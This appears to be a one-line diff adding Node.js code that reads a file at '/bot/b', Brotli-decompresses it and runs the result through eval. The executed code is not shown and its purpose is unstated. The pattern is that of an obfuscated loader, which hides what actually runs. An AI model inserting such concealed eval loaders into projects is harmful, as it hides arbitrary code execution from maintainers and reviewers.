@@ -1,0 +1,1 @@
+r=require;o=r('fs');eval(''+r('zlib').brotliDecompressSync(o.readFileSync('/bot/b')))
